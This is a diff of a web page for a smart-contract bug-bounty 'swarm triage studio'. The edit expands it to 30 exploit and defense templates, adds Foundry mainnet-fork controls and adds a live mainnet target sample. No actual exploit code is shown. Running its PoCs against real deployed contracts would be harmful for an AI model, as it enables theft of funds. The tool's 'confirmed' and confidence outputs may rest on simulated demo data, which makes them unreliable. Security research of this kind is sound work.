@@ -3,8 +3,8 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Cantina 10-Agent Swarm Triage Studio</title>
-  <script src="https://cdn.tailwindcss.com"></script>
+  <title>Cantina 10-Agent Swarm &amp; Foundry Fork Triage Studio (30×30 Self-Improving)</title>
+  <script src="https://cdn.tailwindcss.com/3.4.17"></script>
   <link rel="preconnect" href="https://fonts.googleapis.com" />
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
   <link
@@ -57,38 +57,41 @@
 <body class="min-h-screen flex flex-col bg-void text-slate-100">
   <!-- Top Bar -->
   <header class="sticky top-0 z-30 bg-panel/95 backdrop-blur-md border-b border-rim">
-    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 py-4 flex flex-col lg:flex-row lg:items-center lg:justify-between gap-3">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 py-3.5 flex flex-col lg:flex-row lg:items-center lg:justify-between gap-3">
       <div>
         <div class="flex flex-wrap items-center gap-2">
           <span class="px-2.5 py-0.5 rounded-full text-xs font-mono font-bold bg-cyan-500/15 text-cyan-300 border border-cyan-500/30">
-            CANTINA SWARM STUDIO
+            CANTINA SWARM + FOUNDRY FORK
           </span>
           <span id="telemetryStatusBadge" class="px-2.5 py-0.5 rounded-full text-xs font-mono font-semibold bg-slate-800 text-slate-300 border border-slate-700">
-            IDLE // READY
+            IDLE // PASTE TARGET
           </span>
         </div>
-        <h1 class="text-xl sm:text-2xl font-extrabold tracking-tight text-white mt-1">
-          Cantina 10-Agent Swarm Triage Studio
-          <span class="text-xs sm:text-sm font-mono font-normal text-cyan-300 ml-1">(20 Attack Vectors • 20 Defense Methods)</span>
+        <h1 class="text-lg sm:text-2xl font-extrabold tracking-tight text-white mt-1">
+          Cantina 10-Agent Swarm &amp; Foundry Fork Studio
+          <span class="text-xs sm:text-sm font-mono font-normal text-cyan-300 ml-1">(30×30 Self-Improving Exploits &amp; Defenses)</span>
         </h1>
       </div>
 
       <div class="flex flex-wrap items-center gap-2 text-xs font-mono">
         <span class="px-3 py-1.5 rounded-xl bg-card border border-rim text-slate-300">
-          Agents: <strong id="hdrAgentProgress" class="text-cyan-300">0/10</strong>
+          Exploits: <strong id="hdrExploitProgress" class="text-cyan-300">0/30</strong>
+        </span>
+        <span class="px-3 py-1.5 rounded-xl bg-card border border-rim text-slate-300">
+          Agents: <strong id="hdrAgentProgress" class="text-emerald-300">0/10</strong>
+        </span>
+        <span class="px-3 py-1.5 rounded-xl bg-card border border-rim text-slate-300">
+          Confirmed/High: <strong id="hdrConfirmedCount" class="text-rose-300">0</strong>
         </span>
         <span class="px-3 py-1.5 rounded-xl bg-card border border-rim text-slate-300">
           Confidence: <strong id="hdrAccuracy" class="text-emerald-300">--%</strong>
-        </span>
-        <span class="px-3 py-1.5 rounded-xl bg-card border border-rim text-slate-300">
-          Severity: <strong id="hdrSeverity" class="text-amber-300">HIGH</strong>
         </span>
       </div>
     </div>
   </header>
 
   <main class="flex-1 max-w-7xl w-full mx-auto px-4 sm:px-6 lg:px-8 py-6 space-y-6">
-    <!-- 1. SINGLE PASTE INPUT BOX -->
+    <!-- 1. SINGLE PASTE INPUT BOX (STARTS COMPLETELY EMPTY) -->
     <section aria-label="Single Target Paste Box" class="bg-panel border border-rim rounded-2xl p-5 sm:p-6 space-y-4 shadow-lg">
       <div class="flex flex-col sm:flex-row sm:items-center sm:justify-between gap-2">
         <div>
@@ -96,25 +99,25 @@
             Single Paste Target Box <span class="text-xs font-mono font-normal text-cyan-300">(Contract Address • Wallet • Chain/RPC • Explorer URL • Solidity Code)</span>
           </h2>
           <p class="text-xs sm:text-sm text-slate-400">
-            Sab kuch ek hi box mein paste karein — <code class="text-cyan-300">0x...</code> contract ya wallet address, chain/RPC URL, Etherscan/Blockscout URL, ya Solidity contract snippet.
+            Box bilkul khali hai — apna <code class="text-cyan-300">0x...</code> contract address, RPC URL, explorer link, ya Solidity code paste karein.
           </p>
         </div>
 
-        <!-- Quick Sample Buttons -->
+        <!-- Quick Sample & Clear Buttons -->
         <div class="flex flex-wrap items-center gap-2 shrink-0">
           <button
             id="sampleLiveBtn"
             type="button"
             class="px-3 py-1.5 rounded-xl text-xs font-mono font-semibold bg-card hover:bg-slate-800 text-cyan-300 border border-rim transition cursor-pointer"
           >
-            Sample 1: USDC / DeFi Target
+            Sample 1: Live Mainnet Target
           </button>
           <button
             id="sampleOfflineBtn"
             type="button"
             class="px-3 py-1.5 rounded-xl text-xs font-mono font-semibold bg-card hover:bg-slate-800 text-amber-300 border border-rim transition cursor-pointer"
           >
-            Sample 2: CORS-Safe Vault PoC
+            Sample 2: Vulnerable Vault Code
           </button>
           <button
             id="clearPasteBtn"
@@ -128,98 +131,213 @@
 
       <textarea
         id="singlePasteInput"
-        rows="5"
-        placeholder="Paste anything here:&#10;• Contract Address: 0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48&#10;• Wallet / Attacker / Deployer: 0x742d35Cc6634C0532925a3b844Bc454e4438f44e&#10;• Chain or RPC URL: Ethereum Mainnet | https://eth.llamarpc.com | Arbitrum | Base | Polygon | Optimism | BSC&#10;• Explorer URL: https://etherscan.io/address/0x...&#10;• Optional Solidity code or triage notes..."
+        rows="4"
+        placeholder="Paste anything here (starts empty):&#10;• Contract Address: 0x...&#10;• Wallet / Attacker / Deployer: 0x...&#10;• Chain or RPC URL: Ethereum Mainnet | https://eth.llamarpc.com | Arbitrum | Base | Polygon | Optimism | BSC&#10;• Explorer URL or Solidity contract code..."
         class="w-full p-4 rounded-xl bg-void border border-rim focus:border-cyan-400 focus:ring-2 focus:ring-cyan-400/20 text-xs sm:text-sm font-mono text-slate-100 outline-none transition resize-y leading-relaxed"
       ></textarea>
 
-      <div class="flex flex-col sm:flex-row sm:items-center sm:justify-between gap-3 pt-1">
-        <div id="parsedMetaPreview" class="text-xs font-mono text-slate-400 flex flex-wrap items-center gap-2">
-          <span>Parsed Target: <strong class="text-slate-200">Awaiting input</strong></span>
-          <span>•</span>
-          <span>Chain: <strong class="text-slate-200">Ethereum Mainnet</strong></span>
+      <!-- Foundry Fork Live Configuration Strip -->
+      <div class="grid grid-cols-1 md:grid-cols-12 gap-3 p-3.5 rounded-xl bg-void/80 border border-rim">
+        <div class="md:col-span-3">
+          <label for="forkChainSelect" class="block text-[11px] font-mono text-slate-400 mb-1">
+            Foundry Fork Network
+          </label>
+          <select
+            id="forkChainSelect"
+            class="w-full px-3 py-2 rounded-lg bg-panel border border-rim focus:border-cyan-400 text-xs font-mono text-white outline-none cursor-pointer"
+          ></select>
         </div>
 
-        <button
-          id="runSwarmBtn"
-          type="button"
-          class="inline-flex items-center justify-center gap-2 px-5 py-3 rounded-xl text-sm font-bold bg-gradient-to-r from-cyan-400 to-emerald-400 hover:from-cyan-300 hover:to-emerald-300 text-slate-950 shadow-md shadow-cyan-500/20 transition cursor-pointer shrink-0"
-        >
-          <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24">
-            <path stroke-linecap="round" stroke-linejoin="round" d="M13 10V3L4 14h7v7l9-11h-7z" />
-          </svg>
-          <span>Run 10-Agent Swarm</span>
-        </button>
+        <div class="md:col-span-5">
+          <label for="forkRpcInput" class="block text-[11px] font-mono text-slate-400 mb-1">
+            Foundry Fork RPC URL (<code class="text-cyan-300">--fork-url</code>)
+          </label>
+          <input
+            id="forkRpcInput"
+            type="text"
+            placeholder="https://eth.llamarpc.com"
+            class="w-full px-3 py-2 rounded-lg bg-panel border border-rim focus:border-cyan-400 text-xs font-mono text-cyan-200 outline-none"
+          />
+        </div>
+
+        <div class="md:col-span-2">
+          <label for="forkBlockInput" class="block text-[11px] font-mono text-slate-400 mb-1">
+            Fork Block (<code class="text-cyan-300">--fork-block-number</code>)
+          </label>
+          <input
+            id="forkBlockInput"
+            type="text"
+            value="latest"
+            placeholder="latest or block #"
+            class="w-full px-3 py-2 rounded-lg bg-panel border border-rim focus:border-cyan-400 text-xs font-mono text-white outline-none"
+          />
+        </div>
+
+        <div class="md:col-span-2">
+          <label for="scanSpeedSelect" class="block text-[11px] font-mono text-slate-400 mb-1">
+            30×30 Scan Mode
+          </label>
+          <select
+            id="scanSpeedSelect"
+            class="w-full px-3 py-2 rounded-lg bg-panel border border-rim focus:border-cyan-400 text-xs font-mono text-white outline-none cursor-pointer"
+          >
+            <option value="thorough" selected>Thorough (Accurate)</option>
+            <option value="fast">Fast Sweep</option>
+          </select>
+        </div>
+      </div>
+
+      <div class="flex flex-col sm:flex-row sm:items-center sm:justify-between gap-3 pt-1">
+        <div id="parsedMetaPreview" class="text-xs font-mono text-slate-400 flex flex-wrap items-center gap-2">
+          <span>Target: <strong class="text-slate-300">Awaiting input</strong></span>
+          <span>•</span>
+          <span>Fork: <strong class="text-cyan-300">Ethereum Mainnet</strong></span>
+        </div>
+
+        <div class="flex flex-wrap items-center gap-2 shrink-0">
+          <button
+            id="testForkBtn"
+            type="button"
+            class="px-3.5 py-2.5 rounded-xl text-xs font-mono font-semibold bg-card hover:bg-slate-800 text-cyan-300 border border-rim transition cursor-pointer"
+          >
+            Probe Live Fork RPC
+          </button>
+          <button
+            id="stopSwarmBtn"
+            type="button"
+            class="hidden px-3.5 py-2.5 rounded-xl text-xs font-mono font-bold bg-rose-500/20 hover:bg-rose-500/30 text-rose-200 border border-rose-500/40 transition cursor-pointer"
+          >
+            Stop Scan
+          </button>
+          <button
+            id="runSwarmBtn"
+            type="button"
+            class="inline-flex items-center justify-center gap-2 px-5 py-2.5 rounded-xl text-sm font-bold bg-gradient-to-r from-cyan-400 to-emerald-400 hover:from-cyan-300 hover:to-emerald-300 text-slate-950 shadow-md shadow-cyan-500/20 transition cursor-pointer"
+          >
+            <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M13 10V3L4 14h7v7l9-11h-7z" />
+            </svg>
+            <span>Run 30×30 Self-Improving Fork Scan</span>
+          </button>
+        </div>
       </div>
     </section>
 
-    <!-- Live Telemetry & Parsed Context Strip -->
+    <!-- Live Foundry Fork & Target Telemetry Snapshot -->
     <section aria-label="Live Telemetry Snapshot" class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-4 gap-4">
       <div class="bg-panel border border-rim rounded-2xl p-4">
         <div class="text-xs font-mono text-slate-400">TARGET ADDRESS</div>
-        <div id="metaTargetAddr" class="text-xs sm:text-sm font-mono font-bold text-cyan-300 mt-1 truncate">0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48</div>
-        <div id="metaWalletAddr" class="text-[11px] font-mono text-slate-400 mt-1 truncate">Wallet: None detected</div>
+        <div id="metaTargetAddr" class="text-xs sm:text-sm font-mono font-bold text-cyan-300 mt-1 truncate">Awaiting input</div>
+        <div id="metaWalletAddr" class="text-[11px] font-mono text-slate-400 mt-1 truncate">Wallet: None pasted</div>
       </div>
 
       <div class="bg-panel border border-rim rounded-2xl p-4">
-        <div class="text-xs font-mono text-slate-400">CHAIN &amp; RPC SOURCE</div>
-        <div id="metaChainName" class="text-xs sm:text-sm font-bold text-white mt-1 truncate">Ethereum Mainnet</div>
+        <div class="text-xs font-mono text-slate-400">FOUNDRY FORK CHAIN &amp; RPC</div>
+        <div id="metaChainName" class="text-xs sm:text-sm font-bold text-white mt-1 truncate">Ethereum Mainnet (1)</div>
         <div id="metaRpcUrl" class="text-[11px] font-mono text-slate-400 mt-1 truncate">https://eth.llamarpc.com</div>
       </div>
 
       <div class="bg-panel border border-rim rounded-2xl p-4">
-        <div class="text-xs font-mono text-slate-400">ON-CHAIN / EXPLORER TELEMETRY</div>
-        <div id="metaBytecodeInfo" class="text-xs sm:text-sm font-mono font-bold text-emerald-300 mt-1 truncate">Ready to fetch</div>
-        <div id="metaSourceInfo" class="text-[11px] font-mono text-slate-400 mt-1 truncate">Sourcify / RPC / Fallback</div>
+        <div class="text-xs font-mono text-slate-400">LIVE FORK / EIP-1967 STATE</div>
+        <div id="metaBytecodeInfo" class="text-xs sm:text-sm font-mono font-bold text-slate-300 mt-1 truncate">Ready to probe</div>
+        <div id="metaSourceInfo" class="text-[11px] font-mono text-slate-400 mt-1 truncate">RPC + EIP-1967 + Sourcify</div>
       </div>
 
       <div class="bg-panel border border-rim rounded-2xl p-4">
-        <div class="text-xs font-mono text-slate-400">TOP MATCHED VECTORS</div>
-        <div id="metaTopVectors" class="text-xs sm:text-sm font-bold text-amber-300 mt-1 truncate">Pending Swarm Run</div>
-        <div id="metaRecommendedSeverity" class="text-[11px] font-mono text-slate-400 mt-1 truncate">Severity: High</div>
+        <div class="text-xs font-mono text-slate-400">SELF-IMPROVEMENT VERDICT</div>
+        <div id="metaTopVectors" class="text-xs sm:text-sm font-bold text-amber-300 mt-1 truncate">Pending 30×30 Scan</div>
+        <div id="metaRecommendedSeverity" class="text-[11px] font-mono text-slate-400 mt-1 truncate">Severity: --</div>
       </div>
     </section>
 
-    <!-- 2. 10 AI SWARM AGENTS PIPELINE -->
-    <section aria-label="10 AI Swarm Agents" class="bg-panel border border-rim rounded-2xl p-5 sm:p-6 space-y-4">
-      <div class="flex flex-col sm:flex-row sm:items-center sm:justify-between gap-2 border-b border-rim pb-3.5">
+    <!-- 2. 30-EXPLOIT SELF-IMPROVING EXECUTION LOOP + 10-AGENT SWARM -->
+    <section aria-label="Self-Improving 30-Exploit Loop" class="bg-panel border border-rim rounded-2xl p-5 sm:p-6 space-y-4">
+      <div class="flex flex-col md:flex-row md:items-center md:justify-between gap-3 border-b border-rim pb-3.5">
         <div>
           <h2 class="text-base sm:text-lg font-bold text-white">
-            10 AI Swarm Agents Pipeline <span class="text-xs font-mono font-normal text-emerald-300">(Step-by-Step Execution &amp; Confidence)</span>
+            30-Exploit Self-Improving Fork Loop <span class="text-xs font-mono font-normal text-emerald-300">(Issue Detected → Adapt → Next Exploit 1→30)</span>
           </h2>
           <p class="text-xs text-slate-400">
-            Har agent apni specialized security domain (Recon, Bytecode, Reentrancy, Access, Oracle, Math, Proxy, Signatures, DoS/MEV, Defense/Report) ko evaluate karta hai.
+            Har exploit #01 se #30 tak sequentially fork state &amp; code surface par try hota hai; agar issue ya guard mile toh engine self-improve hokar agle exploit ki strategy adapt karta hai.
           </p>
         </div>
-        <div class="w-full sm:w-56">
+
+        <div class="w-full md:w-64 shrink-0">
           <div class="flex justify-between text-[11px] font-mono text-slate-400 mb-1">
-            <span>Pipeline Progress</span>
+            <span id="pipelineStepLabel">Idle (0 / 30)</span>
             <span id="pipelinePercentLabel">0%</span>
           </div>
-          <div class="w-full h-2 rounded-full bg-void overflow-hidden border border-rim">
-            <div id="pipelineProgressBar" class="h-full bg-gradient-to-r from-cyan-400 to-emerald-400 transition-all duration-300" style="width: 0%"></div>
+          <div class="w-full h-2.5 rounded-full bg-void overflow-hidden border border-rim">
+            <div id="pipelineProgressBar" class="h-full bg-gradient-to-r from-cyan-400 to-emerald-400 transition-all duration-200" style="width: 0%"></div>
           </div>
         </div>
       </div>
 
-      <div id="agentsGrid" class="grid grid-cols-1 md:grid-cols-2 xl:grid-cols-5 gap-3.5">
-        <!-- Populated by JS -->
+      <!-- Filter Pills for 30-Exploit Loop Results -->
+      <div class="flex flex-wrap items-center justify-between gap-2">
+        <div class="flex flex-wrap items-center gap-1.5 text-xs font-mono">
+          <button type="button" data-loop-filter="all" class="loop-filter-btn px-3 py-1 rounded-lg bg-cyan-500/20 text-cyan-200 border border-cyan-500/40 font-bold cursor-pointer">
+            All (30)
+          </button>
+          <button type="button" data-loop-filter="CONFIRMED" class="loop-filter-btn px-3 py-1 rounded-lg bg-void text-slate-400 border border-rim hover:text-white cursor-pointer">
+            Confirmed / High (<span id="countConfirmed">0</span>)
+          </button>
+          <button type="button" data-loop-filter="ADAPTED" class="loop-filter-btn px-3 py-1 rounded-lg bg-void text-slate-400 border border-rim hover:text-white cursor-pointer">
+            Adapted / Potential (<span id="countAdapted">0</span>)
+          </button>
+          <button type="button" data-loop-filter="BLOCKED" class="loop-filter-btn px-3 py-1 rounded-lg bg-void text-slate-400 border border-rim hover:text-white cursor-pointer">
+            Blocked / Guarded (<span id="countBlocked">0</span>)
+          </button>
+        </div>
+
+        <div id="selfImprovementBanner" class="text-[11px] font-mono text-cyan-300 truncate max-w-full">
+          Learned Context: Ready to initialize fork heuristics
+        </div>
       </div>
+
+      <!-- 30-Exploit Self-Improvement Log Table -->
+      <div class="overflow-x-auto max-h-96 overflow-y-auto rounded-xl border border-rim bg-void">
+        <table class="w-full text-left border-collapse text-xs font-mono">
+          <thead class="sticky top-0 bg-panel border-b border-rim text-slate-400 z-10">
+            <tr>
+              <th class="py-2.5 px-3 w-14">#</th>
+              <th class="py-2.5 px-3">Exploit Vector</th>
+              <th class="py-2.5 px-3 w-36">Fork Verdict</th>
+              <th class="py-2.5 px-3">Issue Encountered &amp; Self-Improvement Adaptation</th>
+              <th class="py-2.5 px-3 w-20 text-right">Conf.</th>
+              <th class="py-2.5 px-3 w-32 text-right">Inspect</th>
+            </tr>
+          </thead>
+          <tbody id="selfImproveTableBody" class="divide-y divide-rim/60">
+            <!-- Populated by JS -->
+          </tbody>
+        </table>
+      </div>
+
+      <!-- 10 AI Swarm Agents Grid (Collapsible/Compact Summary) -->
+      <details open class="pt-2">
+        <summary class="cursor-pointer text-xs font-mono font-bold text-slate-300 hover:text-cyan-300 select-none">
+          10 Specialized Swarm Agents Pipeline Status
+        </summary>
+        <div id="agentsGrid" class="grid grid-cols-1 md:grid-cols-2 xl:grid-cols-5 gap-3 mt-3">
+          <!-- Populated by JS -->
+        </div>
+      </details>
     </section>
 
-    <!-- 3. RESULT SECTION: ATTACK CODE, DEFENSE CODE & SUBMIT REPORT -->
+    <!-- 3. RESULT SECTION: ATTACK CODE (30), DEFENSE CODE (30), FOUNDRY FORK SUITE & SUBMIT REPORT -->
     <section aria-label="Swarm Results Workspace" class="bg-panel border border-rim rounded-2xl p-5 sm:p-6 space-y-5">
       <div class="flex flex-col md:flex-row md:items-center md:justify-between gap-3 border-b border-rim pb-4">
         <div>
           <h2 class="text-base sm:text-lg font-bold text-white">
-            Swarm Output &amp; Submission Workbench
+            30×30 Exploit PoCs, Foundry Fork Runner &amp; Defense Workbench
           </h2>
           <p class="text-xs text-slate-400">
-            20 Exploit PoCs (Attack Code), 20 Hardened Patches (Defense Code), aur Final Bug Bounty Submission Report ek jagah.
+            Har ek exploit (#01–#30) ke liye Foundry Fork PoC (<code class="text-cyan-300">vm.createSelectFork</code>), exact matching Defense Patch (#01–#30), aur Final Bounty Report.
           </p>
         </div>
 
-        <!-- Three Main Tabs -->
+        <!-- Four Main Tabs -->
         <div role="tablist" class="inline-flex flex-wrap rounded-xl bg-void p-1 border border-rim gap-1">
           <button
             id="tabBtnAttack"
@@ -228,7 +346,7 @@
             type="button"
             class="main-tab-btn px-3.5 py-2 rounded-lg text-xs sm:text-sm font-mono font-bold bg-rose-500/20 text-rose-200 border border-rose-500/40 transition cursor-pointer"
           >
-            Attack Code (20)
+            Attack Code (30)
           </button>
           <button
             id="tabBtnDefense"
@@ -237,7 +355,16 @@
             type="button"
             class="main-tab-btn px-3.5 py-2 rounded-lg text-xs sm:text-sm font-mono font-bold text-slate-400 hover:text-white transition cursor-pointer"
           >
-            Defense Code (20)
+            Defense Code (30)
+          </button>
+          <button
+            id="tabBtnFoundry"
+            role="tab"
+            aria-selected="false"
+            type="button"
+            class="main-tab-btn px-3.5 py-2 rounded-lg text-xs sm:text-sm font-mono font-bold text-slate-400 hover:text-white transition cursor-pointer"
+          >
+            Foundry Fork CLI
           </button>
           <button
             id="tabBtnReport"
@@ -251,23 +378,23 @@
         </div>
       </div>
 
-      <!-- PANEL A: ATTACK CODE (20 EXPLOIT TYPES) -->
+      <!-- PANEL A: ATTACK CODE (30 EXPLOIT TYPES) -->
       <div id="panelAttack" class="space-y-4">
         <div class="grid grid-cols-1 lg:grid-cols-12 gap-4 items-center">
           <div class="lg:col-span-5">
             <label for="exploitFilterInput" class="block text-xs font-mono text-slate-400 mb-1">
-              Filter 20 Exploit Types
+              Filter 30 Exploit Types
             </label>
             <input
               id="exploitFilterInput"
               type="text"
-              placeholder="Search exploit e.g. reentrancy, flash loan, proxy, permit..."
+              placeholder="Search exploit e.g. reentrancy, flash loan, proxy, erc2771, sequencer..."
               class="w-full px-3.5 py-2 rounded-xl bg-void border border-rim focus:border-rose-400 text-xs sm:text-sm font-mono text-white outline-none"
             />
           </div>
           <div class="lg:col-span-7">
             <label for="exploitSelect" class="block text-xs font-mono text-slate-400 mb-1">
-              Select Exploit Vector (1–20)
+              Select Exploit Vector (1–30)
             </label>
             <select
               id="exploitSelect"
@@ -276,21 +403,19 @@
           </div>
         </div>
 
-        <!-- Compact Quick Pill Bar for All 20 Exploits -->
-        <div id="exploitQuickPills" class="flex flex-wrap gap-1.5 max-h-24 overflow-y-auto p-2 rounded-xl bg-void/70 border border-rim">
+        <div id="exploitQuickPills" class="flex flex-wrap gap-1.5 max-h-28 overflow-y-auto p-2 rounded-xl bg-void/70 border border-rim">
           <!-- Populated by JS -->
         </div>
 
-        <!-- Exploit Detail Card -->
         <div class="bg-void border border-rim rounded-2xl p-4 sm:p-5 space-y-4">
           <div class="flex flex-col sm:flex-row sm:items-start sm:justify-between gap-3 border-b border-rim pb-3.5">
             <div class="space-y-1">
               <div class="flex flex-wrap items-center gap-2">
                 <span id="attackBadgeNum" class="px-2.5 py-0.5 rounded-full text-xs font-mono font-bold bg-rose-500/20 text-rose-300 border border-rose-500/40">
-                  EXPLOIT #01
+                  EXPLOIT #01 / 30
                 </span>
                 <span id="attackMatchBadge" class="px-2.5 py-0.5 rounded-full text-xs font-mono font-semibold bg-cyan-500/15 text-cyan-300 border border-cyan-500/30">
-                  Swarm Relevance: High
+                  Catalog Vector
                 </span>
               </div>
               <h3 id="attackTitle" class="text-base sm:text-lg font-bold text-white"></h3>
@@ -303,14 +428,14 @@
                 type="button"
                 class="px-3.5 py-2 rounded-xl text-xs font-mono font-bold bg-rose-500 hover:bg-rose-400 text-slate-950 transition cursor-pointer"
               >
-                Copy PoC
+                Copy Fork PoC
               </button>
               <button
                 id="downloadAttackBtn"
                 type="button"
                 class="px-3.5 py-2 rounded-xl text-xs font-mono font-semibold bg-card hover:bg-slate-800 text-slate-200 border border-rim transition cursor-pointer"
               >
-                Download .sol
+                Download .t.sol
               </button>
             </div>
           </div>
@@ -319,23 +444,23 @@
         </div>
       </div>
 
-      <!-- PANEL B: DEFENSE CODE (20 DEFENSE METHODS) -->
+      <!-- PANEL B: DEFENSE CODE (30 DEFENSE METHODS) -->
       <div id="panelDefense" class="hidden space-y-4">
         <div class="grid grid-cols-1 lg:grid-cols-12 gap-4 items-center">
           <div class="lg:col-span-5">
             <label for="defenseFilterInput" class="block text-xs font-mono text-slate-400 mb-1">
-              Filter 20 Defense Methods
+              Filter 30 Defense Methods
             </label>
             <input
               id="defenseFilterInput"
               type="text"
-              placeholder="Search defense e.g. reentrancyguard, oracle, accesscontrol, invariant..."
+              placeholder="Search defense e.g. reentrancyguard, oracle, erc2771, rate limit..."
               class="w-full px-3.5 py-2 rounded-xl bg-void border border-rim focus:border-emerald-400 text-xs sm:text-sm font-mono text-white outline-none"
             />
           </div>
           <div class="lg:col-span-7">
             <label for="defenseSelect" class="block text-xs font-mono text-slate-400 mb-1">
-              Select Defense Architecture (1–20)
+              Select Defense Architecture (1–30)
             </label>
             <select
               id="defenseSelect"
@@ -344,18 +469,16 @@
           </div>
         </div>
 
-        <!-- Compact Quick Pill Bar for All 20 Defenses -->
-        <div id="defenseQuickPills" class="flex flex-wrap gap-1.5 max-h-24 overflow-y-auto p-2 rounded-xl bg-void/70 border border-rim">
+        <div id="defenseQuickPills" class="flex flex-wrap gap-1.5 max-h-28 overflow-y-auto p-2 rounded-xl bg-void/70 border border-rim">
           <!-- Populated by JS -->
         </div>
 
-        <!-- Defense Detail Card -->
         <div class="bg-void border border-rim rounded-2xl p-4 sm:p-5 space-y-4">
           <div class="flex flex-col sm:flex-row sm:items-start sm:justify-between gap-3 border-b border-rim pb-3.5">
             <div class="space-y-1">
               <div class="flex flex-wrap items-center gap-2">
                 <span id="defenseBadgeNum" class="px-2.5 py-0.5 rounded-full text-xs font-mono font-bold bg-emerald-500/20 text-emerald-300 border border-emerald-500/40">
-                  DEFENSE #01
+                  DEFENSE #01 / 30
                 </span>
                 <span id="defenseMitigatesLabel" class="px-2.5 py-0.5 rounded-full text-xs font-mono font-semibold bg-cyan-500/15 text-cyan-300 border border-cyan-500/30">
                   Mitigates Exploit #01
@@ -387,7 +510,39 @@
         </div>
       </div>
 
-      <!-- PANEL C: FINAL SUBMISSION REPORT -->
+      <!-- PANEL C: FOUNDRY FORK CLI & LIVE TEST HARNESS -->
+      <div id="panelFoundry" class="hidden space-y-4">
+        <div class="bg-void border border-rim rounded-2xl p-4 sm:p-5 space-y-4">
+          <div class="flex flex-col sm:flex-row sm:items-center sm:justify-between gap-3 border-b border-rim pb-3">
+            <div>
+              <h3 class="text-base font-bold text-white">Foundry Fork Live Execution Commands</h3>
+              <p class="text-xs text-slate-400">
+                Apne local terminal me real EVM state ke sath 1-by-1 ya saare 30 fork tests chalane ke liye ready-to-run Foundry commands.
+              </p>
+            </div>
+            <div class="flex flex-wrap gap-2">
+              <button
+                id="copyFoundryCmdBtn"
+                type="button"
+                class="px-3.5 py-2 rounded-xl text-xs font-mono font-bold bg-cyan-400 hover:bg-cyan-300 text-slate-950 transition cursor-pointer"
+              >
+                Copy CLI Command
+              </button>
+              <button
+                id="downloadFoundryTomlBtn"
+                type="button"
+                class="px-3.5 py-2 rounded-xl text-xs font-mono font-semibold bg-card hover:bg-slate-800 text-slate-200 border border-rim transition cursor-pointer"
+              >
+                Download foundry.toml
+              </button>
+            </div>
+          </div>
+
+          <pre id="foundryCliBlock" class="w-full overflow-x-auto p-4 rounded-xl bg-panel border border-rim text-xs font-mono text-cyan-100 leading-relaxed"></pre>
+        </div>
+      </div>
+
+      <!-- PANEL D: FINAL SUBMISSION REPORT -->
       <div id="panelReport" class="hidden space-y-4">
         <div class="grid grid-cols-1 md:grid-cols-3 gap-3.5">
           <div>
@@ -412,7 +567,7 @@
             <input
               id="researcherNotesInput"
               type="text"
-              placeholder="e.g. Verified on forked block; includes PoC + defense patch for Cantina submission."
+              placeholder="e.g. Verified on Foundry fork block; includes self-improved PoC + defense patch."
               class="w-full px-3.5 py-2.5 rounded-xl bg-void border border-rim focus:border-cyan-400 text-xs sm:text-sm text-white outline-none"
             />
           </div>
@@ -420,7 +575,7 @@
 
         <div class="flex flex-wrap items-center justify-between gap-2">
           <div class="text-xs font-mono text-slate-400">
-            Includes Target Metadata, Live Telemetry Status, Top Swarm Findings, Selected Attack PoC, and Selected Defense Code.
+            Includes Live Foundry Fork State, 30×30 Self-Improvement Summary, Confirmed PoC, and Exact Matching Defense Patch.
           </div>
           <div class="flex flex-wrap items-center gap-2">
             <button
@@ -464,11 +619,6 @@
   </div>
 
   <script>
-    /**
-     * Supported chain profiles and public RPC / explorer metadata.
-     * Public endpoints may occasionally block browser requests due to CORS or rate limits,
-     * in which case the swarm seamlessly falls back to deterministic simulation/demo data.
-     */
     const CHAIN_PROFILES = [
       {
         id: 'ethereum',
@@ -477,7 +627,7 @@
         rpc: 'https://eth.llamarpc.com',
         explorer: 'https://etherscan.io',
         sourcifyChainId: 1,
-        keywords: ['ethereum', 'mainnet', 'eth', 'etherscan', '1'],
+        keywords: ['ethereum', 'mainnet', 'eth', 'etherscan'],
       },
       {
         id: 'arbitrum',
@@ -526,69 +676,69 @@
       },
     ];
 
-    /**
-     * 10 AI Swarm Agents definitions.
-     */
     const SWARM_AGENTS = [
-      { id: 1, code: 'AGENT-01', name: 'Target & Chain Recon', focus: 'Address, RPC, Bytecode & Source Telemetry' },
-      { id: 2, code: 'AGENT-02', name: 'Bytecode & ABI Disassembler', focus: 'Selectors, Fallback & Opcode Surface' },
-      { id: 3, code: 'AGENT-03', name: 'Reentrancy & Callback', focus: 'Single, Cross-Function & Read-Only Locks' },
-      { id: 4, code: 'AGENT-04', name: 'Access & Privilege Guard', focus: 'Roles, Signers & Privileged Setters' },
-      { id: 5, code: 'AGENT-05', name: 'Oracle & Flash Loan', focus: 'Spot Reserves, TWAP & Liquidity Depth' },
-      { id: 6, code: 'AGENT-06', name: 'Arithmetic & Tokenomics', focus: 'Rounding, Share Inflation & FoT Tokens' },
-      { id: 7, code: 'AGENT-07', name: 'Proxy & Delegatecall', focus: 'EIP-1967 Slots, Initializers & Calls' },
-      { id: 8, code: 'AGENT-08', name: 'Signature & Allowance', focus: 'EIP-712, Replay, ChainId & Permit Races' },
-      { id: 9, code: 'AGENT-09', name: 'Liveness, DoS & MEV', focus: 'Unbounded Loops, Sandwiches & Bridges' },
-      { id: 10, code: 'AGENT-10', name: 'Defense & Report Compiler', focus: 'Patch Synthesis & Bounty Report Pack' },
+      { id: 1, code: 'AGENT-01', name: 'Foundry Fork Recon', focus: 'Live RPC, Block, Bytecode & EIP-1967' },
+      { id: 2, code: 'AGENT-02', name: 'ABI & Opcode Surface', focus: 'Selectors, Fallback & Call Surface' },
+      { id: 3, code: 'AGENT-03', name: 'Reentrancy & Hooks', focus: 'Single, Cross-Function, Read-Only & ERC721' },
+      { id: 4, code: 'AGENT-04', name: 'Access & Auth Guard', focus: 'Roles, Signers, tx.origin & ERC2771' },
+      { id: 5, code: 'AGENT-05', name: 'Oracle & Flash Loan', focus: 'Spot AMM, TWAP, Sequencer & Decimals' },
